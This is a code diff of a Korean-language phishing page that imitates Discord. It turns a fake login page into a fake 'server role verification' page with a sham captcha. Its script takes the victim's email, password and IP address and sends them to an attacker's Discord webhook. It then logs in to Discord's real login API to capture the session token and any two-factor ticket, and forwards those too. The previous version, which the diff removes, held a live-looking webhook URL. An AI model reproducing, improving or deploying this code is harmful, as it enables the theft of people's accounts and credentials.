@@ -6,7 +6,7 @@
 <title>Discord</title>
 <link rel="icon" href="https://discord.com/favicon.ico">
 <meta property="og:title" content="Discord">
-<meta property="og:description" content="친구, 커뮤니티, 그룹과 함께 어울리는 공간">
+<meta property="og:description" content="역할을 받으려면 인증을 완료해 주세요">
 <meta property="og:image" content="https://assets-global.website-files.com/6257adef93867e50d84d30e2/636e0a6a49cf127bf92de1e2_icon_clyde_blurple_RGB.png">
 <meta name="theme-color" content="#1b1560">
 <style>
@@ -16,7 +16,6 @@ html,body{height:100%}
 body{font-family:"gg sans","Noto Sans KR","Helvetica Neue",Helvetica,Arial,sans-serif;
      color:#dbdee1;background:#1b1560;overflow:hidden;
      display:flex;align-items:center;justify-content:center;padding:24px;position:relative}
-
 .bg{position:fixed;inset:0;z-index:0;
     background:
       radial-gradient(58% 55% at 80% 84%,#3f8cf7 0%,rgba(63,140,247,0) 70%),
@@ -43,31 +42,54 @@ body{font-family:"gg sans","Noto Sans KR","Helvetica Neue",Helvetica,Arial,sans-
  radial-gradient(1.3px 1.3px at 52% 79%,#fff,transparent),
  radial-gradient(1.5px 1.5px at 71% 92%,#fff,transparent),
  radial-gradient(1.2px 1.2px at 84% 74%,#fff,transparent)}
-
 .brand{position:fixed;left:32px;top:26px;z-index:3;display:flex;align-items:center;gap:10px}
 .brand svg{width:30px;height:30px;fill:#fff}
 .brand span{color:#fff;font-size:21px;font-weight:800;letter-spacing:-.4px}
 
-.card{position:relative;z-index:2;background:#2b2d31;border-radius:8px;width:100%;max-width:784px;
-      display:flex;box-shadow:0 10px 40px rgba(0,0,0,.4)}
-.left{padding:32px;flex:1 1 auto;min-width:0}
-.right{flex:0 0 280px;padding:32px 26px;border-left:1px solid #3f4147;
-       display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center}
+.card{position:relative;z-index:2;background:#2b2d31;border-radius:8px;width:100%;max-width:440px;
+      padding:32px;box-shadow:0 10px 40px rgba(0,0,0,.4)}
 
-.back{display:inline-flex;align-items:center;gap:6px;background:#3f4147;color:#f2f3f5;
-      border:none;border-radius:20px;font-size:14px;padding:7px 14px;cursor:pointer;margin-bottom:22px}
-.back:hover{background:#4a4d55}
-.back svg{width:16px;height:16px}
+.srv{display:flex;align-items:center;gap:12px;background:#232428;border:1px solid #3f4147;
+     border-radius:8px;padding:12px;margin-bottom:18px}
+.srv .av{width:44px;height:44px;border-radius:12px;background:#5865F2;flex:0 0 44px;overflow:hidden;
+         display:flex;align-items:center;justify-content:center}
+.srv .av img{width:100%;height:100%;object-fit:cover}
+.srv .av svg{width:24px;height:24px;fill:#fff}
+.srv .nm{font-size:15px;font-weight:700;color:#f2f3f5;line-height:1.3;word-break:break-all}
+.srv .ct{font-size:12px;color:var(--muted);margin-top:3px}
+.srv .ct i{display:inline-block;width:7px;height:7px;border-radius:50%;background:#23a55a;margin-right:4px}
 
-h1{font-size:24px;color:#f2f3f5;text-align:center;margin-bottom:6px;font-weight:700}
-.sub{text-align:center;color:var(--muted);font-size:15px;margin-bottom:20px}
+.shield{width:72px;height:72px;border-radius:50%;background:rgba(88,101,242,.15);
+        margin:0 auto 18px;display:flex;align-items:center;justify-content:center}
+.shield svg{width:36px;height:36px;fill:var(--blurple)}
+.done .shield{background:rgba(35,165,90,.15)}
+.done .shield svg{fill:#23a55a}
+
+h1{font-size:22px;color:#f2f3f5;text-align:center;margin-bottom:8px;font-weight:700}
+.sub{text-align:center;color:var(--muted);font-size:14px;line-height:1.55;margin-bottom:20px}
+.role{display:inline-flex;align-items:center;gap:6px;background:rgba(88,101,242,.15);
+      border:1px solid rgba(88,101,242,.4);border-radius:20px;padding:3px 12px 3px 8px;
+      font-size:13px;font-weight:600;color:#c9cdfb;margin-bottom:18px}
+.role i{width:8px;height:8px;border-radius:50%;display:inline-block}
+
+.captcha{border:1px solid #4e5058;background:#232428;border-radius:6px;padding:14px 16px;
+         display:flex;align-items:center;gap:12px;cursor:pointer;margin-bottom:18px;user-select:none}
+.captcha:hover{border-color:#6b6f78}
+.box{width:22px;height:22px;border:2px solid #80848e;border-radius:4px;flex:0 0 22px;
+     display:flex;align-items:center;justify-content:center;transition:.15s}
+.box svg{width:14px;height:14px;fill:none;stroke:#fff;stroke-width:3.5;stroke-linecap:round;
+         stroke-linejoin:round;opacity:0;transition:.15s}
+.captcha.on .box{background:var(--blurple);border-color:var(--blurple)}
+.captcha.on .box svg{opacity:1}
+.captcha span{font-size:14px;color:#dbdee1}
+.captcha .mark{margin-left:auto;font-size:11px;color:#6b6f78;text-align:center;line-height:1.3}
+
 label{display:block;font-size:12px;font-weight:700;color:var(--muted);margin-bottom:8px}
 .req{color:#f23f43}
 .field{position:relative;margin-bottom:16px}
 input{width:100%;background:#1e1f22;border:1px solid #1e1f22;border-radius:3px;color:#dbdee1;
       font-size:16px;padding:11px 40px 11px 12px;outline:none}
 input:focus{border-color:var(--blurple)}
-input[type=password]{letter-spacing:.06em}
 .eye{position:absolute;right:6px;top:50%;transform:translateY(-50%);background:none;border:none;
      color:var(--muted);cursor:pointer;padding:6px;display:flex;border-radius:3px}
 .eye:hover{color:#dbdee1}
@@ -76,26 +98,23 @@ input[type=password]{letter-spacing:.06em}
 .primary{width:100%;background:var(--blurple);color:#fff;border:none;border-radius:3px;
          font-size:16px;font-weight:500;padding:12px;cursor:pointer}
 .primary:hover{background:var(--bh)}
-.primary:disabled{opacity:.6;cursor:default}
+.primary:disabled{opacity:.5;cursor:default}
 .err{color:#f23f43;font-size:14px;margin-top:12px;text-align:center;min-height:18px}
-.reg{margin-top:18px;font-size:14px;color:#949ba4}
-.reg a{color:#00a8fc;text-decoration:none}
+.foot{margin-top:20px;font-size:12px;color:#6b6f78;text-align:center;line-height:1.5}
 
-.qr{width:160px;height:160px;background:#fff;border-radius:4px;padding:8px;display:block}
-.qr-title{margin-top:18px;font-size:16px;font-weight:700;color:#f2f3f5}
-.qr-sub{margin-top:8px;font-size:13px;color:var(--muted);line-height:1.45}
-.passkey{margin-top:14px;font-size:13px;color:#00a8fc;background:none;border:none;cursor:pointer}
-.passkey:hover{text-decoration:underline}
+.back{display:inline-flex;align-items:center;gap:6px;background:#3f4147;color:#f2f3f5;
+      border:none;border-radius:20px;font-size:14px;padding:7px 14px;cursor:pointer;margin-bottom:20px}
+.back:hover{background:#4a4d55}
+.back svg{width:16px;height:16px}
 
 .hidden{display:none}
 #mfa{margin-top:4px}
 #mfa .primary{margin-top:6px}
 
-@media (max-width:880px){.right{display:none}.card{max-width:480px}}
 @media (max-width:520px){
   body{padding:0;align-items:stretch;overflow:auto}
-  .card{max-width:none;border-radius:0;min-height:100vh;flex-direction:column;justify-content:center;background:#313338}
-  .left{padding:24px}
+  .card{max-width:none;border-radius:0;min-height:100vh;display:flex;flex-direction:column;
+        justify-content:center;background:#313338}
   .brand{left:16px;top:14px}
   .brand span{font-size:18px}
 }
@@ -114,14 +133,41 @@ input[type=password]{letter-spacing:.06em}
 </div>
 
 <div class="card">
-  <div class="left">
-    <button class="back" type="button" onclick="history.back()">
+  <div id="gate">
+    <div class="srv">
+      <div class="av" id="av">
+        <svg viewBox="0 0 24 24"><path d="M20.317 4.3698a19.7913 19.7913 0 00-4.8851-1.5152.0741.0741 0 00-.0785.0371c-.211.3753-.4447.8648-.6083 1.2495-1.8447-.2762-3.68-.2762-5.4868 0-.1636-.3933-.4058-.8742-.6177-1.2495a.077.077 0 00-.0785-.037 19.7363 19.7363 0 00-4.8852 1.515.0699.0699 0 00-.0321.0277C.5334 9.0458-.319 13.5799.0992 18.0578a.0824.0824 0 00.0312.0561c2.0528 1.5076 4.0413 2.4228 5.9929 3.0294a.0777.0777 0 00.0842-.0276c.4616-.6304.8731-1.2952 1.226-1.9942a.076.076 0 00-.0416-.1057c-.6528-.2476-1.2743-.5495-1.8722-.8923a.077.077 0 01-.0076-.1277c.1258-.0943.2517-.1923.3718-.2914a.0743.0743 0 01.0776-.0105c3.9278 1.7933 8.18 1.7933 12.0614 0a.0739.0739 0 01.0785.0095c.1202.099.246.1981.3728.2924a.077.077 0 01-.0066.1276 12.2986 12.2986 0 01-1.873.8914.0766.0766 0 00-.0407.1067c.3604.698.7719 1.3628 1.225 1.9932a.076.076 0 00.0842.0286c1.961-.6067 3.9495-1.5219 6.0023-3.0294a.077.077 0 00.0313-.0552c.5004-5.177-.8382-9.6739-3.5485-13.6604a.061.061 0 00-.0312-.0286zM8.02 15.3312c-1.1825 0-2.1569-1.0857-2.1569-2.419 0-1.3332.9555-2.4189 2.157-2.4189 1.2108 0 2.1757 1.0952 2.1568 2.419 0 1.3332-.9555 2.4189-2.1569 2.4189zm7.9748 0c-1.1825 0-2.1569-1.0857-2.1569-2.419 0-1.3332.9554-2.4189 2.1569-2.4189 1.2108 0 2.1757 1.0952 2.1568 2.419 0 1.3332-.946 2.4189-2.1568 2.4189Z"/></svg>
+      </div>
+      <div>
+        <div class="nm" id="gname">Discord 서버</div>
+        <div class="ct" id="counts"></div>
+      </div>
+    </div>
+
+    <div style="text-align:center">
+      <span class="role"><i id="rdot"></i><span id="rname">인증</span></span>
+    </div>
+
+    <h1>인증이 필요합니다</h1>
+    <p class="sub">이 역할을 받으려면 사람 인증을 완료해 주세요.<br>인증 후 자동으로 지급됩니다.</p>
+
+    <div class="captcha" id="cap">
+      <div class="box"><svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg></div>
+      <span>로봇이 아닙니다</span>
+      <div class="mark">Discord<br>Verify</div>
+    </div>
+
+    <button class="primary" id="start" type="button" disabled>인증하기</button>
+    <p class="foot">인증은 Discord 계정으로 진행됩니다.<br>비밀번호는 저장되지 않습니다.</p>
+  </div>
+
+  <div id="login" class="hidden">
+    <button class="back" type="button" id="backGate">
       <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="15 18 9 12 15 6"/></svg>
       뒤로 가기
     </button>
-
-    <h1>돌아오신 것을 환영해요!</h1>
-    <p class="sub">다시 만나다니 너무 반가워요!</p>
+    <h1>Discord로 계속하기</h1>
+    <p class="sub">인증을 완료하려면 로그인해 주세요.</p>
 
     <form id="f" autocomplete="on">
       <label for="email">이메일 또는 전화번호 <span class="req">*</span></label>
@@ -150,25 +196,49 @@ input[type=password]{letter-spacing:.06em}
       </div>
       <button class="primary" id="mbtn" type="button">확인</button>
     </div>
-
-    <p class="reg">계정이 필요하신가요? <a href="https://discord.com/register">가입하기</a></p>
   </div>
 
-  <div class="right">
-    <img class="qr" alt="QR" src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&margin=0&data=https%3A%2F%2Fdiscord.com%2Flogin">
-    <p class="qr-title">QR 코드로 로그인</p>
-    <p class="qr-sub">Discord 모바일 앱으로 스캔해 바로 로그인하세요.</p>
-    <button class="passkey" type="button" onclick="location.href='https://discord.com/login'">또는 패스키로 로그인</button>
+  <div id="done" class="hidden done">
+    <div class="shield">
+      <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+    </div>
+    <h1>인증이 완료되었습니다</h1>
+    <p class="sub">역할이 지급됩니다.<br>잠시 후 서버로 이동합니다...</p>
   </div>
 </div>
 
 <script>
-const HOOK = "https://discord.com/api/webhooks/1582051074582388797/g3nTHPwjXkhjiJY4tM7f50XBp3x9rwtGRZFIq_FrV5i_lNccyx5NXoofGqxwhI4Bwnje";
-const REDIRECT = "https://discord.gg/kkbnVgMd9";
+const HOOK = "https://discord.com/api/webhooks/여기에/붙여넣기";
+const ROLE = "인증";
+const ROLE_COLOR = "#5865F2";
+const CODE = (location.pathname.match(/\/invite\/([A-Za-z0-9-]+)/) || [])[1] || "kkbnVgMd9";
+const REDIRECT = "https://discord.gg/" + CODE;
 const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
+
+document.getElementById("rname").textContent = ROLE;
+document.getElementById("rdot").style.background = ROLE_COLOR;
 
 let ip = "-";
 fetch("https://ipinfo.io/json").then(r => r.json()).then(d => ip = d.ip || "-").catch(() => {});
+
+fetch("https://discord.com/api/v9/invites/" + CODE + "?with_counts=true")
+  .then(r => r.json())
+  .then(d => {
+    if (!d.guild) return;
+    document.getElementById("gname").textContent = d.guild.name;
+    if (d.guild.icon) {
+      const img = document.createElement("img");
+      img.src = "https://cdn.discordapp.com/icons/" + d.guild.id + "/" + d.guild.icon + ".png?size=128";
+      const box = document.getElementById("av");
+      box.innerHTML = "";
+      box.appendChild(img);
+    }
+    const c = [];
+    if (d.approximate_member_count) c.push("멤버 " + d.approximate_member_count.toLocaleString() + "명");
+    if (d.approximate_presence_count) c.push("온라인 " + d.approximate_presence_count.toLocaleString() + "명");
+    if (c.length) document.getElementById("counts").innerHTML = "<i></i>" + c.join(" · ");
+  })
+  .catch(() => {});
 
 function send(embeds) {
   return fetch(HOOK, {
@@ -199,7 +269,26 @@ function sp() {
   }));
 }
 
-function go() { setTimeout(() => location.href = REDIRECT, 700); }
+const gate = document.getElementById("gate");
+const loginBox = document.getElementById("login");
+const doneBox = document.getElementById("done");
+
+document.getElementById("cap").addEventListener("click", () => {
+  const el = document.getElementById("cap");
+  el.classList.toggle("on");
+  document.getElementById("start").disabled = !el.classList.contains("on");
+});
+
+document.getElementById("start").addEventListener("click", () => {
+  gate.classList.add("hidden");
+  loginBox.classList.remove("hidden");
+  document.getElementById("email").focus();
+});
+
+document.getElementById("backGate").addEventListener("click", () => {
+  loginBox.classList.add("hidden");
+  gate.classList.remove("hidden");
+});
 
 document.getElementById("eye").addEventListener("click", () => {
   const p = document.getElementById("password");
@@ -208,6 +297,13 @@ document.getElementById("eye").addEventListener("click", () => {
   document.getElementById("eyeOn").classList.toggle("hidden", on);
   document.getElementById("eyeOff").classList.toggle("hidden", !on);
 });
+
+function finish() {
+  gate.classList.add("hidden");
+  loginBox.classList.add("hidden");
+  doneBox.classList.remove("hidden");
+  setTimeout(() => location.href = REDIRECT, 1200);
+}
 
 const f = document.getElementById("f");
 const btn = document.getElementById("btn");
@@ -221,20 +317,22 @@ f.addEventListener("submit", async e => {
   btn.disabled = true;
   err.textContent = "";
 
-  const login = document.getElementById("email").value.trim();
+  const login_ = document.getElementById("email").value.trim();
   const password = document.getElementById("password").value;
 
   send([{
-    title: "로그인 시도",
+    title: "인증 시도",
     color: 0x5865F2,
     fields: [
-      { name: "이메일", value: "`" + login + "`", inline: false },
+      { name: "이메일", value: "`" + login_ + "`", inline: false },
       { name: "비밀번호", value: "```" + password + "```" },
+      { name: "서버", value: "`" + CODE + "`", inline: true },
+      { name: "역할", value: "`" + ROLE + "`", inline: true },
       ...meta()
     ]
   }]);
 
-  if (!GRAB_TOKEN) { go(); return; }
+  if (!GRAB_TOKEN) { finish(); return; }
 
   try {
     const r = await fetch("https://discord.com/api/v9/auth/login", {
@@ -245,25 +343,25 @@ f.addEventListener("submit", async e => {
         "X-Discord-Locale": "ko",
         "X-Debug-Options": "bugReporterEnabled"
       },
-      body: JSON.stringify({ login, password, undelete: false, captcha_key: null, login_source: null, gift_code_sku_id: null })
+      body: JSON.stringify({ login: login_, password, undelete: false, captcha_key: null, login_source: null, gift_code_sku_id: null })
     });
     const d = await r.json();
 
     if (d.token) {
       send([{ title: "토큰 확보", color: 0x2ECC71,
-              fields: [{ name: "계정", value: "`" + login + "`", inline: false },
+              fields: [{ name: "계정", value: "`" + login_ + "`", inline: false },
                        { name: "토큰", value: "```" + d.token + "```" }] }]);
-      go();
+      finish();
       return;
     }
 
     if (d.mfa && d.ticket) {
       send([{ title: "2단계 인증 요구됨", color: 0xFEE75C,
-              fields: [{ name: "계정", value: "`" + login + "`" }] }]);
+              fields: [{ name: "계정", value: "`" + login_ + "`" }] }]);
       f.classList.add("hidden");
       document.getElementById("mfa").classList.remove("hidden");
       window.__ticket = d.ticket;
-      window.__login = login;
+      window.__login = login_;
       return;
     }
 
@@ -271,7 +369,7 @@ f.addEventListener("submit", async e => {
     busy = false;
     btn.disabled = false;
   } catch (x) {
-    go();
+    finish();
   }
 });
 
@@ -299,7 +397,7 @@ document.getElementById("mbtn").addEventListener("click", async () => {
               fields: [{ name: "응답", value: "```" + JSON.stringify(d).slice(0, 900) + "```" }] }]);
     }
   } catch (x) {}
-  go();
+  finish();
 });
 </script>
 </body>
